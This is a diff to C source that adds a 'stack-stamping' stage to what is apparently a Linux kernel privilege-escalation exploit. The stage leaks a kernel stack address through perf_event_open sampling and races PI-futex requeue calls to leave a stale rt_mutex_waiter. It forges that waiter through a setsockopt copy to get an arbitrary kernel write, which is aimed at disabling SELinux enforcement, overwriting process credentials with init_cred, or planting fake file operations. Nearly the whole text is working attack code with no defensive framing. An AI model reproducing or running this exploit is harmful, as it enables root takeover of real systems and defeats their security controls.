@@ -290,6 +290,410 @@ void run_main_route_threads(void) {
   pthread_join(main_waiter_th, NULL);
 }
 
+/* ---------------- alioth-style stack-stamping stage (k419) ---------------
+ * W's stale rt_mutex_waiter is on its own kernel stack after
+ * FUTEX_WAIT_REQUEUE_PI returns; stamp_waiter() then overlaps it with
+ * do_ip_setsockopt's 264-byte copy onto the same stack (the family check fails
+ * after the copy, which is fine).  H_B then triggers rb_erase_cached on the
+ * forged tree_entry: writes *(right) = pc. */
+#define STAGE_MCAST_BLOCK_SOURCE 43
+#define STAGE_T2_TIMEOUT_MS 1500
+#define STAGE_CL_TIMEOUT_MS 200
+#define STAGE_WAITER_DEPTH 0x378
+#define STAGE_STAMP_DEPTH  0x3f0
+#define STAGE_STAMP_OFF(f) (STAGE_STAMP_DEPTH - STAGE_WAITER_DEPTH + (f))
+#define STAGE_W_PC    0x00   /* tree_entry.__rb_parent_color */
+#define STAGE_W_RIGHT 0x08   /* tree_entry.rb_right (write target) */
+#define STAGE_W_LEFT  0x10   /* tree_entry.rb_left */
+#define STAGE_W_TASK  0x30
+#define STAGE_W_LOCK  0x38
+#define STAGE_W_PRIO  0x40
+#define STAGE_W_DLINE 0x48
+/* init_stack from k419 kallsyms: image offset; address ends in 0x00 so the
+ * SELinux enforcing byte becomes 0. */
+#define STAGE_INIT_STACK_OFF 0x23F0000ULL
+
+struct stage_fset {
+  int L, L2, M1, M2, Bf, K;
+  volatile int cl_req, cl_done, cl_ret;
+};
+static struct stage_fset stage_fss[32];
+static int stage_nfs;
+static struct stage_fset *stage_fs;
+static int stage_sock = -1;
+static uint64_t stage_pc, stage_right, stage_lock, stage_task, stage_stack_base;
+static volatile int s_h_locked, s_h_unlock;
+static volatile int s_t1_go, s_t1_owns_l, s_t1_blocked_m1;
+static volatile int s_t2_go, s_t2_owns_m1, s_t2_done, s_t2_ret;
+static volatile int s_w_owns_bf, s_w_owns_m2, s_w_queued, s_w_returned, s_w_ret;
+static volatile int s_stamp_go, s_w_stamped, s_stamp_ret;
+static volatile int s_hb_go, s_hb_started, s_hb_ret;
+static volatile int s_tid_w, s_tid_hb;
+
+static int stage_tid_of(void) { return (int)syscall(SYS_gettid); }
+
+static void stage_ms(int n) {
+  struct timespec ts = { .tv_sec = n / 1000, .tv_nsec = (long)(n % 1000) * 1000000L };
+  nanosleep(&ts, NULL);
+}
+
+static void stage_waitv(volatile int *p) { while (!*p) sched_yield(); }
+
+static int stage_waitms(volatile int *p, int lim) {
+  for (int i = 0; i < lim; i++) { if (*p) return 1; stage_ms(1); }
+  return *p ? 1 : 0;
+}
+
+static int stage_fut(int *u, int op, int val, void *to, int *u2, int v3) {
+  long r;
+  errno = 0;
+  r = syscall(SYS_futex, u, op, val, to, u2, v3);
+  return (r < 0) ? -errno : (int)r;
+}
+
+static int stage_lock_pi(int *u) {
+  return stage_fut(u, FUTEX_LOCK_PI | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0);
+}
+
+static int stage_lock_pi_to(int *u, long ms_to) {
+  struct timespec ts;
+  clock_gettime(CLOCK_REALTIME, &ts);
+  ts.tv_sec += ms_to / 1000;
+  ts.tv_nsec += (ms_to % 1000) * 1000000L;
+  if (ts.tv_nsec >= 1000000000L) { ts.tv_sec++; ts.tv_nsec -= 1000000000L; }
+  return stage_fut(u, FUTEX_LOCK_PI | FUTEX_PRIVATE_FLAG, 0, &ts, NULL, 0);
+}
+
+static int stage_unlock_pi(int *u) {
+  return stage_fut(u, FUTEX_UNLOCK_PI | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0);
+}
+
+static int stage_cmp_requeue_pi(int *u, int *u2) {
+  return stage_fut(u, FUTEX_CMP_REQUEUE_PI | FUTEX_PRIVATE_FLAG, 1,
+                   (void *)(uintptr_t)1, u2, 0);
+}
+
+/* ---------------- perf self-stack leak -------------------------------- */
+struct stage_prec { uint64_t ip, sp; };
+
+static int stage_perf_open(void) {
+  struct perf_event_attr pe;
+  memset(&pe, 0, sizeof(pe));
+  pe.type = PERF_TYPE_SOFTWARE;
+  pe.size = sizeof(pe);
+  pe.config = PERF_COUNT_SW_CPU_CLOCK;
+  pe.sample_period = 60;
+  pe.sample_type = PERF_SAMPLE_IP | PERF_SAMPLE_REGS_INTR;
+  pe.sample_regs_intr = (1ULL << 33) - 1;
+  pe.wakeup_events = 64;
+  pe.exclude_user = 1;
+  pe.exclude_hv = 1;
+  pe.disabled = 1;
+  return (int)syscall(__NR_perf_event_open, &pe, 0, -1, -1, 0);
+}
+
+static int stage_collect(struct stage_prec *out, int max) {
+  int fd = stage_perf_open();
+  size_t data_sz = 4096 * 1024;
+  void *base;
+  uint64_t head, tail;
+  int n = 0;
+
+  if (fd < 0) { pr_warning("[stage] perf_event_open errno=%d\n", errno); return 0; }
+  base = mmap(NULL, data_sz + 4096, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
+  if (base == MAP_FAILED) { pr_warning("[stage] perf mmap errno=%d\n", errno); close(fd); return 0; }
+  ioctl(fd, PERF_EVENT_IOC_RESET, 0);
+  ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
+  for (long i = 0; i < 400000L; i++) syscall(SYS_getppid);
+  ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
+  {
+    struct perf_event_mmap_page *meta = base;
+    unsigned char *data = (unsigned char *)base + 4096;
+    head = meta->data_head;
+    __sync_synchronize();
+    tail = meta->data_tail;
+    while (tail < head && n < max) {
+      struct perf_event_header hdr;
+      size_t off = tail % data_sz;
+      memcpy(&hdr, data + off, sizeof(hdr));
+      if (hdr.size < sizeof(hdr) || tail + hdr.size > head) break;
+      if (hdr.type == PERF_RECORD_SAMPLE) {
+        unsigned char *p = data + off + sizeof(hdr);
+        uint64_t regs[33];
+        memcpy(&out[n].ip, p, 8);
+        p += 16;
+        memcpy(regs, p, sizeof(regs));
+        out[n].sp = regs[31];
+        n++;
+      }
+      tail += hdr.size;
+    }
+    meta->data_tail = tail;
+  }
+  munmap(base, data_sz + 4096);
+  close(fd);
+  return n;
+}
+
+static uint64_t stage_leak_own_stack(void) {
+  enum { NS = 8192 };
+  struct stage_prec *rs = malloc(NS * sizeof(*rs));
+  uint64_t blocks[64] = {0}, lo = ~0ULL, maj = 0;
+  int bcnt[64] = {0};
+  int n, i, k, nb = 0, ok = 0, best = 0;
+
+  if (!rs) return 0;
+  n = stage_collect(rs, NS);
+  for (i = 0; i < n; i++) {
+    uint64_t sp = rs[i].sp, b;
+    if ((sp >> 40) != 0xffffffULL) continue;
+    if (sp < lo) lo = sp;
+    ok++;
+    b = sp & ~0x3fffULL;
+    for (k = 0; k < nb; k++) if (blocks[k] == b) break;
+    if (k == nb) { if (nb >= 64) continue; blocks[nb] = b; bcnt[nb] = 0; nb++; }
+    if (++bcnt[k] > best) { best = bcnt[k]; maj = b; }
+  }
+  free(rs);
+  if (ok < 16 || !maj) {
+    pr_warning("[stage] W stack leak failed n=%d ok=%d\n", n, ok);
+    return 0;
+  }
+  pr_info("[stage] W stack n=%d ok=%d lo=%llx base=%llx votes=%d/%d\n",
+          n, ok, (unsigned long long)lo, (unsigned long long)maj, best, ok);
+  return maj;
+}
+
+static void stage_dangle_drop(struct stage_fset *fs) {
+  int req = fs->cl_req;
+  fs->cl_ret = stage_lock_pi_to(&fs->K, STAGE_CL_TIMEOUT_MS);
+  __sync_synchronize();
+  fs->cl_done = req;
+  __sync_synchronize();
+}
+
+static int stage_cleanup(struct stage_fset *fs) {
+  int req, i, r;
+
+  if (!s_w_returned) return 0;
+  r = stage_lock_pi(&fs->K);
+  if (r) { pr_warning("[stage] cleanup lock K=%d\n", r); return 1; }
+  req = fs->cl_done + 1;
+  __sync_synchronize();
+  fs->cl_req = req;
+  __sync_synchronize();
+  for (i = 0; i < 3000 && fs->cl_done != req; i++) stage_ms(1);
+  stage_unlock_pi(&fs->K);
+  if (fs->cl_done != req) { pr_warning("[stage] cleanup no ack\n"); return 2; }
+  pr_info("[stage] cleanup ret=%d\n", fs->cl_ret);
+  return (fs->cl_ret == -ETIMEDOUT) ? 0 : 3;
+}
+
+static void stage_stamp_waiter(void) {
+  unsigned char buf[0x108];
+  int r;
+
+  memset(buf, 0, sizeof(buf));
+  *(uint16_t *)(buf + 0x08) = AF_INET;
+  *(uint16_t *)(buf + 0x88) = AF_INET;
+  *(uint64_t *)(buf + STAGE_STAMP_OFF(STAGE_W_PC))    = stage_pc;
+  *(uint64_t *)(buf + STAGE_STAMP_OFF(STAGE_W_RIGHT)) = stage_right;
+  *(uint64_t *)(buf + STAGE_STAMP_OFF(STAGE_W_LEFT))  = 0;
+  *(uint64_t *)(buf + STAGE_STAMP_OFF(STAGE_W_TASK))  = stage_task;
+  *(uint64_t *)(buf + STAGE_STAMP_OFF(STAGE_W_LOCK))  = stage_lock;
+  *(uint32_t *)(buf + STAGE_STAMP_OFF(STAGE_W_PRIO))  = 111;
+  *(uint64_t *)(buf + STAGE_STAMP_OFF(STAGE_W_DLINE)) = 0;
+  errno = 0;
+  r = setsockopt(stage_sock, IPPROTO_IP, STAGE_MCAST_BLOCK_SOURCE, buf, sizeof(buf));
+  s_stamp_ret = (r < 0) ? -errno : r;
+}
+
+static void *stage_w_thr(void *a) {
+  struct stage_fset *fs = stage_fs;
+  int r;
+  (void)a;
+  s_tid_w = stage_tid_of();
+  stage_stack_base = stage_leak_own_stack();
+  __sync_synchronize();
+  stage_lock_pi(&fs->Bf);
+  s_w_owns_bf = 1;
+  __sync_synchronize();
+  stage_lock_pi(&fs->M2);
+  s_w_owns_m2 = 1;
+  __sync_synchronize();
+
+  stage_waitv(&s_w_queued);
+  r = stage_fut(&fs->L2, FUTEX_WAIT_REQUEUE_PI | FUTEX_PRIVATE_FLAG, 0, NULL, &fs->L, 0);
+  s_w_ret = r;
+  s_w_returned = 1;
+  __sync_synchronize();
+
+  stage_waitv(&s_stamp_go);
+  stage_stamp_waiter();
+  s_w_stamped = 1;
+  __sync_synchronize();
+
+  {
+    int seen = 0;
+    for (;;) {
+      if (fs->cl_req != seen) {
+        seen = fs->cl_req;
+        stage_dangle_drop(fs);
+      }
+    }
+  }
+  return NULL;
+}
+
+static void *stage_h_thr(void *a) {
+  (void)a;
+  stage_lock_pi(&stage_fs->L);
+  s_h_locked = 1;
+  __sync_synchronize();
+  stage_waitv(&s_h_unlock);
+  stage_unlock_pi(&stage_fs->L);
+  return NULL;
+}
+
+static void *stage_t1_thr(void *a) {
+  (void)a;
+  stage_waitv(&s_t1_go);
+  stage_lock_pi(&stage_fs->L);
+  s_t1_owns_l = 1;
+  __sync_synchronize();
+  stage_ms(20);
+  s_t1_blocked_m1 = 1;
+  __sync_synchronize();
+  stage_lock_pi(&stage_fs->M1);
+  return NULL;
+}
+
+static void *stage_t2_thr(void *a) {
+  (void)a;
+  stage_waitv(&s_t2_go);
+  stage_lock_pi(&stage_fs->M1);
+  s_t2_owns_m1 = 1;
+  __sync_synchronize();
+  stage_ms(20);
+  s_t2_ret = stage_lock_pi_to(&stage_fs->M2, STAGE_T2_TIMEOUT_MS);
+  s_t2_done = 1;
+  __sync_synchronize();
+  return NULL;
+}
+
+static void *stage_hb_thr(void *a) {
+  struct stage_fset *fs = stage_fs;
+  (void)a;
+  s_tid_hb = stage_tid_of();
+  s_hb_started = 1;
+  __sync_synchronize();
+  stage_waitv(&s_hb_go);
+  s_hb_ret = stage_lock_pi(&fs->Bf);
+  __sync_synchronize();
+  return NULL;
+}
+
+/* One full stage: trigger rb_erase_cached write *(right) = pc. */
+static int run_stack_stage(uint64_t pc, uint64_t right) {
+  pthread_t thH, thT1, thT2, thW, thHB;
+  struct stage_fset *fs;
+  int r1, r2, i;
+
+  if (stage_nfs >= 32) { pr_error("[stage] out of futex slots\n"); return 1; }
+  if (stage_sock < 0) {
+    stage_sock = socket(AF_INET, SOCK_DGRAM, 0);
+    if (stage_sock < 0) { pr_error("[stage] socket errno=%d\n", errno); return 1; }
+  }
+  fs = &stage_fss[stage_nfs++];
+  memset((void *)fs, 0, sizeof(*fs));
+  stage_fs = fs;
+  stage_pc = pc;
+  stage_right = right;
+  stage_task = text_addr(INIT_TASK);
+  stage_lock = 0;
+  stage_stack_base = 0;
+
+  s_h_locked = s_h_unlock = 0;
+  s_t1_go = s_t1_owns_l = s_t1_blocked_m1 = 0;
+  s_t2_go = s_t2_owns_m1 = s_t2_done = s_t2_ret = 0;
+  s_w_owns_bf = s_w_owns_m2 = s_w_queued = s_w_returned = s_w_ret = 0;
+  s_stamp_go = s_w_stamped = s_stamp_ret = 0;
+  s_hb_go = s_hb_started = s_hb_ret = 0;
+  s_tid_w = s_tid_hb = 0;
+
+  pr_info("[stage] pc=%llx right=%llx\n",
+          (unsigned long long)pc, (unsigned long long)right);
+  pthread_create(&thW, NULL, stage_w_thr, NULL);
+  for (i = 0; i < 3000 && !stage_stack_base; i++) stage_ms(1);
+  if (!stage_stack_base) { pr_error("[stage] W stack leak failed\n"); return 1; }
+  stage_lock = stage_stack_base + 0x100;
+
+  pthread_create(&thH, NULL, stage_h_thr, NULL);
+  pthread_create(&thT1, NULL, stage_t1_thr, NULL);
+  pthread_create(&thT2, NULL, stage_t2_thr, NULL);
+  pthread_create(&thHB, NULL, stage_hb_thr, NULL);
+
+  if (!stage_waitms(&s_h_locked, 3000) ||
+      !stage_waitms(&s_w_owns_bf, 3000) ||
+      !stage_waitms(&s_w_owns_m2, 3000)) {
+    pr_error("[stage] setup wait failed\n");
+    return 1;
+  }
+
+  s_t2_go = 1; __sync_synchronize();
+  if (!stage_waitms(&s_t2_owns_m1, 3000)) { pr_error("[stage] T2 no M1\n"); return 1; }
+  stage_ms(120);
+  s_t1_go = 1; __sync_synchronize();
+  stage_ms(150);
+  s_h_unlock = 1; __sync_synchronize();
+  if (!stage_waitms(&s_t1_owns_l, 3000)) { pr_error("[stage] T1 no L\n"); return 1; }
+  stage_ms(150);
+  if (!stage_waitms(&s_t1_blocked_m1, 3000)) { pr_error("[stage] T1 no block\n"); return 1; }
+  stage_ms(250);
+
+  s_w_queued = 1; __sync_synchronize();
+  stage_ms(250);
+  r1 = stage_cmp_requeue_pi(&fs->L2, &fs->L);
+  if (r1 != -EDEADLK) {
+    pr_error("[stage] requeue#1=%d\n", r1);
+    stage_ms(200);
+    stage_cleanup(fs);
+    return 1;
+  }
+  fs->L = 0; __sync_synchronize();
+  stage_ms(50);
+  r2 = stage_cmp_requeue_pi(&fs->L2, &fs->L);
+  (void)r2;
+  if (!stage_waitms(&s_w_returned, 3000)) {
+    pr_error("[stage] W did not return\n");
+    stage_cleanup(fs);
+    return 2;
+  }
+  if (!stage_waitms(&s_t2_done, STAGE_T2_TIMEOUT_MS + 3000)) {
+    pr_error("[stage] T2 timeout\n");
+    stage_cleanup(fs);
+    return 2;
+  }
+  s_stamp_go = 1; __sync_synchronize();
+  if (!stage_waitms(&s_w_stamped, 3000)) {
+    pr_error("[stage] W did not stamp\n");
+    stage_cleanup(fs);
+    return 2;
+  }
+  if (!stage_waitms(&s_hb_started, 3000)) { pr_error("[stage] HB not ready\n"); }
+  setpriority(PRIO_PROCESS, (id_t)s_tid_hb, -10);
+  stage_ms(30);
+  pr_info("[stage] trigger\n");
+  s_hb_go = 1; __sync_synchronize();
+  /* H_B blocks in futex_lock_pi(Bf) forever; do not join it. */
+  stage_ms(300);
+  {
+    int cr = stage_cleanup(fs);
+    if (cr) pr_warning("[stage] cleanup failed=%d\n", cr);
+  }
+  return 0;
+}
+
 static int do_one_write(uintptr_t target, const char *desc, int mode) {
   pr_info("=== %s === target=0x%016zx mode=%d\n", desc, target, mode);
   pselect_child_node = 1;
@@ -298,10 +702,27 @@ static int do_one_write(uintptr_t target, const char *desc, int mode) {
   page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
   if (!page_base) { pr_error("  heap spray failed\n"); clear_pselect_write(); return 0; }
   TIMER("  heap spray done");
-  run_main_route_threads();
-  TIMER("  PI route done");
+
+  uint64_t pc, right;
+  if (mode == 1) {
+    /* *(selinux_state) = init_stack (low byte 0 -> enforcing=0). */
+    right = text_addr(target) & ~(uintptr_t)7;
+    pc = text_addr(KIMAGE_TEXT_BASE + STAGE_INIT_STACK_OFF);
+  } else if (mode == 2) {
+    /* *(child->cred) = init_cred. */
+    pc = text_addr(g_init_cred_image);
+    right = target;
+  } else if (mode == 4) {
+    pc = fake_fops;
+    right = text_addr(target);
+  } else {
+    right = text_addr(target);
+    pc = text_addr(KIMAGE_TEXT_BASE + STAGE_INIT_STACK_OFF);
+  }
+  int ok = (run_stack_stage(pc, right) == 0);
+  TIMER("  PI stack stage done");
   clear_pselect_write();
-  return 1;
+  return ok;
 }
 
 static int check_selinux_off(void) {
